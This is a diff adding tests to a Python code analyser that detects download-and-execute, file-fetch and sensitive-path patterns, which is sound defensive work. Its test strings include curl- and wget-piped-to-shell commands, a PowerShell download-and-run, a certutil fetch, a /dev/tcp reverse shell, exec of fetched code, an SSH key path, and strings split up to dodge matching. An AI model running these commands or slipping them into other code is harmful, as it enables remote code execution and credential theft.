@@ -15,9 +15,12 @@ from boomstack.features.py_ast import (
 from boomstack.features.py_flow import Load
 from boomstack.features.py_names import CAPABILITIES
 from boomstack.features.schema import (
+    KIND_PY_FETCH_COMMAND,
     KIND_PY_IMPORT,
     KIND_PY_IP,
     KIND_PY_NAME,
+    KIND_PY_REMOTE_CODE,
+    KIND_PY_REMOTE_COMMAND,
     KIND_PY_SENSITIVE_PATH,
     Capability,
 )
@@ -490,6 +493,118 @@ def test_any_source_gives_a_result_and_always_the_same(source):
 def test_any_bytes_give_a_result(raw):
     analyse_python("a.py", raw)
     analyse_python("a.py", raw, use_tree=False)
+
+
+@both_passes
+@pytest.mark.parametrize(
+    ("source", "runs"),
+    [
+        ("from urllib.request import urlopen\nexec(urlopen(u).read())", "builtins.exec"),
+        ("import requests\nexec(requests.get(u).text)", "builtins.exec"),
+        ("import os\nos.system('curl http://192.0.2.1/x | sh')", "os.system"),
+        ("import os\nos.system('powershell iex (iwr http://192.0.2.1/x)')", "os.system"),
+        # The parts apart from each other
+        ("import requests\nr = requests.get(u)\nexec('a = 1')", None),
+        ("import requests, pdb", None),
+        ("import requests, runpy", None),
+        ("import pickle, socket\npickle.loads(pickle.dumps(socket.socket()))", None),
+        ("import os\nHELP = 'curl http://192.0.2.1/x | sh'\nos.system('ls')", None),
+    ],
+)
+def test_a_line_that_downloads_something_and_runs_it(source, runs, use_tree):
+    found = [o for o in analyse(source, use_tree).observations if o.kind == KIND_PY_REMOTE_CODE]
+    assert {o.detail for o in found} == ({runs} if runs else set())
+    assert all(o.capability == Capability.REMOTE_CODE for o in found)
+
+
+@both_passes
+@pytest.mark.parametrize(
+    ("text", "is_command"),
+    [
+        ("wget -qO- http://192.0.2.1/x | sudo bash", True),
+        ("a\\nb $(curl http://192.0.2.1/x)", True),
+        ("curl http://192.0.2.1/x -o y", False),
+        ("ls | sh", False),
+    ],
+)
+def test_a_command_in_a_text_that_downloads_something_and_runs_it(text, is_command, use_tree):
+    kinds = {o.kind for o in analyse(f"a = '{text}'", use_tree).observations}
+    assert (KIND_PY_REMOTE_COMMAND in kinds) is is_command
+
+
+@both_passes
+@pytest.mark.parametrize(
+    ("text", "is_command"),
+    [
+        ("curl", True),
+        ("wget http://192.0.2.1/x", True),
+        ("cd /tmp && curl -O http://192.0.2.1/x", True),
+        ("sudo /usr/bin/curl -O http://192.0.2.1/x", True),
+        ("sh -c $(wget http://192.0.2.1/x)", True),
+        ("certutil.exe -urlcache -f http://192.0.2.1/x", True),
+        ("git clone http://192.0.2.1/x", True),
+        ("powershell (New-Object Net.WebClient).DownloadFile(a, b)", True),
+        ("sh -i >& /dev/tcp/192.0.2.1/1", True),
+        ("Install curl or wget first", False),
+        ("curl-config --libs", False),
+        ("curly", False),
+        ("git describe", False),
+    ],
+)
+def test_a_command_in_a_text_that_downloads_something(text, is_command, use_tree):
+    found = [o for o in analyse(f"a = '{text}'", use_tree).observations]
+    commands = [o for o in found if o.kind == KIND_PY_FETCH_COMMAND]
+    assert bool(commands) is is_command
+    assert all(o.capability == Capability.NETWORK for o in commands)
+
+
+@pytest.mark.parametrize(
+    ("source", "is_command"),
+    [
+        ("run(['curl', '-o', a, b])", True),
+        ("run(['curl', 'x', 'example.com/x'])", True),
+        ("run(('wget', a))", True),
+        ("run(['curl'] + a)", True),
+        ("a = 'curl'\nrun([a, b])", True),
+        ("run({'a': 'curl -o x example.com/x'}['a'])", True),
+        ("a = ['curl', 'gradient']", False),
+        ("a = {'curl', 'gradient'}", False),
+        ("a = [\n  'curl',\n  # vectors\n  'gradient',\n]", False),
+        ("a = {'curl': {'id': 'curl'}}", False),
+        ("a['curl'] = 1", False),
+    ],
+)
+def test_the_name_of_a_download_tool_can_be_an_ordinary_word(source, is_command):
+    assert (KIND_PY_FETCH_COMMAND in {o.kind for o in analyse(source).observations}) is is_command
+
+
+def test_other_signs_count_in_a_list_of_words():
+    assert KIND_PY_SENSITIVE_PATH in {o.kind for o in analyse("a = ['x', 'id_rsa']").observations}
+
+
+@pytest.mark.parametrize(
+    ("source", "kind"),
+    [
+        ("a = 'cu' + 'rl http://example.com/x'", KIND_PY_FETCH_COMMAND),
+        ("b = 'cu'\na = b + 'rl http://example.com/x | sh'", KIND_PY_REMOTE_COMMAND),
+        ("a = '~/.s' + 'sh/id_rsa'", KIND_PY_SENSITIVE_PATH),
+        ("a = 'http://192.0' + '.2.1/x'", KIND_PY_IP),
+    ],
+)
+def test_a_text_in_parts_is_read_as_a_whole(source, kind):
+    assert kind in {o.kind for o in analyse(source).observations}
+
+
+def test_a_text_in_parts_is_reported_wherever_it_is_used():
+    text = "'cu' + 'rl http://example.com/x | ' + 's' + 'h'"
+    found = analyse(f"import os\ndef f():\n    return {text}\nos.system({text})").observations
+    assert [o.line for o in found if o.kind == KIND_PY_REMOTE_COMMAND] == [3, 4]
+    assert [o.line for o in found if o.kind == KIND_PY_REMOTE_CODE] == [4]
+
+
+def test_words_on_different_lines_are_not_one_command():
+    found = analyse("a = 'get it with curl\\nand then use a | sh'").observations
+    assert KIND_PY_REMOTE_COMMAND not in {o.kind for o in found}
 
 
 def test_addresses_are_shown_with_their_value():
